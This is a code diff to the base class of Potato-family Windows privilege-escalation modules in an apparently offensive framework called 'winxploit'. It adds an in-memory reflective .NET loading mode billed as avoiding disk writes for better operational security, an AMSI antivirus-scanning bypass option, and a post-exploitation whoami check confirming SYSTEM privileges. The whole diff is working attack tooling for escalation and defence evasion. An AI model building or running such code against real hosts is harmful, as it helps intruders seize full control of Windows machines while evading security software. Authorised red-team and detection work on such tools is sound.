@@ -23,6 +23,7 @@ Subclasses only need to:
 from __future__ import annotations
 
 import abc
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -38,6 +39,8 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Well-known DCOM CLSIDs usable with Potato variants
@@ -153,6 +156,29 @@ class PotatoModuleBase(BaseModule, abc.ABC):
             option_type=OptionType.PATH,
             required=False,
         )
+        self.register_option(
+            name="EXECUTION_MODE",
+            description=(
+                "Execution mode: 'disk' uploads binary to target "
+                "(traditional), 'memory' uses reflective .NET assembly "
+                "loading via PowerShell (no disk touch, better OPSEC)"
+            ),
+            option_type=OptionType.ENUM,
+            required=False,
+            default="disk",
+            choices=["disk", "memory"],
+        )
+        self.register_option(
+            name="AMSI_BYPASS",
+            description=(
+                "AMSI bypass for in-memory mode: 'reflection', 'patch', "
+                "or 'none'. Only used when EXECUTION_MODE=memory."
+            ),
+            option_type=OptionType.ENUM,
+            required=False,
+            default="none",
+            choices=["none", "reflection", "patch"],
+        )
 
     # ------------------------------------------------------------------
     # Privilege check (shared)
@@ -230,10 +256,12 @@ class PotatoModuleBase(BaseModule, abc.ABC):
         The common flow is:
 
         1. Validate options.
-        2. Upload the variant binary to the target.
+        2. Upload the variant binary to the target (disk mode) or
+           prepare the reflective loader (memory mode).
         3. Build variant-specific command-line arguments.
         4. Execute the binary on the target.
-        5. Parse output and report the result.
+        5. Validate token elevation (``whoami`` check).
+        6. Parse output and report the result.
         """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
@@ -252,60 +280,131 @@ class PotatoModuleBase(BaseModule, abc.ABC):
 
         command = self.get_option("COMMAND")
         upload_dir = self.get_option("UPLOAD_DIR")
+        execution_mode = self.get_option("EXECUTION_MODE") or "disk"
+        amsi_bypass = self.get_option("AMSI_BYPASS")
         self.get_option("TIMEOUT")
 
-        # --- 2. Upload binary ---
-        output_lines.append("[*] Uploading exploit binary...")
-        try:
-            remote_path = await self._upload_binary(session, upload_dir)
-            self._uploaded_path = remote_path
-            output_lines.append(f"[+] Binary uploaded to: {remote_path}")
-        except Exception as exc:
-            return ModuleResult.failure(
-                error=f"Binary upload failed: {exc}",
-                output="\n".join(output_lines),
-            )
+        output_lines.append(f"[*] Execution mode: {execution_mode}")
 
-        # --- 3. Build arguments ---
+        # --- 2. Build arguments (needed for both paths) ---
         try:
             cmd_args = self._build_command_args()
-            full_command = f'"{remote_path}" {cmd_args}'
-            output_lines.append(f"[*] Executing: {full_command}")
-            output_lines.append("")
         except Exception as exc:
             return ModuleResult.failure(
                 error=f"Failed to build command arguments: {exc}",
                 output="\n".join(output_lines),
             )
 
-        # --- 4. Execute ---
-        try:
-            stdout, stderr, rc = await self._exec(session, full_command)
+        stdout = ""
+        stderr = ""
+        rc = 0
+        remote_path = ""
 
-            output_lines.append("[*] --- Exploit Output ---")
-            if stdout:
-                for line in stdout.splitlines():
-                    output_lines.append(f"    {line}")
-            if stderr:
-                output_lines.append("[*] --- Stderr ---")
-                for line in stderr.splitlines():
-                    output_lines.append(f"    {line}")
-            output_lines.append("[*] --- End Output ---")
-            output_lines.append("")
-
-        except Exception as exc:
-            return ModuleResult.failure(
-                error=f"Execution failed: {exc}",
-                output="\n".join(output_lines),
+        if execution_mode == "memory":
+            # --- In-memory reflective execution ---
+            output_lines.append(
+                "[*] Using reflective .NET assembly loader (no disk touch)"
             )
 
-        # --- 5. Evaluate result ---
+            try:
+                from winxploit.modules.escalation.potato.reflective_loader import (
+                    ReflectiveLoader,
+                )
+
+                # Resolve the local binary path
+                local_binary = self._resolve_local_binary()
+
+                bypass = amsi_bypass if amsi_bypass != "none" else None
+                loader = ReflectiveLoader(amsi_bypass=bypass)
+
+                output_lines.append(
+                    f"[*] Loading {self.variant_binary} into memory..."
+                )
+                if bypass:
+                    output_lines.append(
+                        f"[*] AMSI bypass: {bypass}"
+                    )
+
+                result = await loader.execute_reflective(
+                    session=session,
+                    binary_path=local_binary,
+                    arguments=cmd_args,
+                    amsi_bypass=bypass,
+                )
+
+                stdout = result.get("stdout", "")
+                stderr = result.get("stderr", "")
+                rc = result.get("return_code", 0)
+
+                output_lines.append(
+                    f"[*] Reflective execution method: {result.get('method', 'unknown')}"
+                )
+
+            except Exception as exc:
+                return ModuleResult.failure(
+                    error=f"Reflective loading failed: {exc}",
+                    output="\n".join(output_lines),
+                )
+        else:
+            # --- Traditional disk-based execution ---
+            output_lines.append("[*] Uploading exploit binary...")
+            try:
+                remote_path = await self._upload_binary(session, upload_dir)
+                self._uploaded_path = remote_path
+                output_lines.append(f"[+] Binary uploaded to: {remote_path}")
+            except Exception as exc:
+                return ModuleResult.failure(
+                    error=f"Binary upload failed: {exc}",
+                    output="\n".join(output_lines),
+                )
+
+            full_command = f'"{remote_path}" {cmd_args}'
+            output_lines.append(f"[*] Executing: {full_command}")
+            output_lines.append("")
+
+            try:
+                stdout, stderr, rc = await self._exec(session, full_command)
+            except Exception as exc:
+                return ModuleResult.failure(
+                    error=f"Execution failed: {exc}",
+                    output="\n".join(output_lines),
+                )
+
+        # --- Log exploit output ---
+        output_lines.append("[*] --- Exploit Output ---")
+        if stdout:
+            for line in stdout.splitlines():
+                output_lines.append(f"    {line}")
+        if stderr:
+            output_lines.append("[*] --- Stderr ---")
+            for line in stderr.splitlines():
+                output_lines.append(f"    {line}")
+        output_lines.append("[*] --- End Output ---")
+        output_lines.append("")
+
+        # --- 5. Evaluate result and validate token ---
         end_time = datetime.now(UTC)
         success = self._evaluate_output(stdout, stderr, rc)
 
+        # Post-exploitation token validation: verify whoami returns SYSTEM
+        token_validated = False
         if success:
+            token_validated = await self._validate_system_token(
+                session, output_lines
+            )
+            if not token_validated:
+                output_lines.append(
+                    "[!] WARNING: Exploit output indicates success but "
+                    "post-exploitation token validation failed. "
+                    "whoami did not return NT AUTHORITY\\SYSTEM."
+                )
+                # Downgrade success -- the exploit may have only partially worked
+                success = False
+
+        if success and token_validated:
             output_lines.append(
-                "[+] SUCCESS: Command executed as SYSTEM"
+                "[+] SUCCESS: Command executed as SYSTEM "
+                "(token validated via whoami)"
             )
             output_lines.append(f"[+] Command: {command}")
             return ModuleResult.ok(
@@ -313,10 +412,12 @@ class PotatoModuleBase(BaseModule, abc.ABC):
                 structured_data={
                     "variant": self.variant_name,
                     "command": command,
+                    "execution_mode": execution_mode,
                     "remote_binary": remote_path,
                     "stdout": stdout,
                     "stderr": stderr,
                     "return_code": rc,
+                    "token_validated": token_validated,
                 },
                 artifacts_created=list(self._artifacts),
                 mitre_techniques_used=["T1134.001"],
@@ -438,6 +539,81 @@ class PotatoModuleBase(BaseModule, abc.ABC):
         )
 
         return remote_path
+
+    async def _validate_system_token(
+        self, session: Any, output_lines: list[str],
+    ) -> bool:
+        """Validate that the current session is running as SYSTEM.
+
+        Executes ``whoami`` on the target and checks that the output
+        contains ``NT AUTHORITY\\SYSTEM``.  This is the definitive
+        post-exploitation check that confirms the token impersonation
+        actually succeeded.
+
+        Args:
+            session: Active session to the target host.
+            output_lines: Mutable output log for status messages.
+
+        Returns:
+            ``True`` if the session is confirmed to be running as
+            ``NT AUTHORITY\\SYSTEM``.
+        """
+        output_lines.append("[*] Validating SYSTEM token via whoami...")
+        try:
+            stdout, _, rc = await self._exec(session, "whoami")
+            whoami_result = stdout.strip().lower()
+            output_lines.append(f"[*] whoami returned: {stdout.strip()}")
+
+            system_indicators = [
+                "nt authority\\system",
+                "nt authority/system",
+                "nt-autorität\\system",  # German locale
+                "autorite nt\\systeme",  # French locale
+                "autoridad nt\\sistema",  # Spanish locale
+            ]
+            if any(ind in whoami_result for ind in system_indicators):
+                output_lines.append("[+] Token validation: CONFIRMED SYSTEM")
+                return True
+
+            output_lines.append(
+                f"[-] Token validation FAILED: running as '{stdout.strip()}', "
+                f"not NT AUTHORITY\\SYSTEM"
+            )
+            return False
+        except Exception as exc:
+            output_lines.append(
+                f"[!] Token validation error: {exc}"
+            )
+            logger.warning("Token validation failed: %s", exc)
+            return False
+
+    def _resolve_local_binary(self) -> str:
+        """Resolve the local path to the variant binary for reflective loading.
+
+        Checks the BINARY_PATH option first, then falls back to the
+        BinaryManager cache.
+
+        Returns:
+            Absolute path to the local binary file.
+
+        Raises:
+            FileNotFoundError: If the binary cannot be located.
+        """
+        custom_path = self.get_option("BINARY_PATH")
+        if custom_path:
+            return custom_path
+
+        from winxploit.modules.escalation.potato.binary_manager import (
+            BinaryManager,
+        )
+        manager = BinaryManager()
+        local_path = manager.get_binary(self.variant_name, verify=False)
+        if local_path is None:
+            raise FileNotFoundError(
+                f"Binary for variant '{self.variant_name}' not found.  "
+                f"Place it in {manager.cache_dir} or set BINARY_PATH."
+            )
+        return local_path
 
     @staticmethod
     def _evaluate_output(stdout: str, stderr: str, rc: int) -> bool:
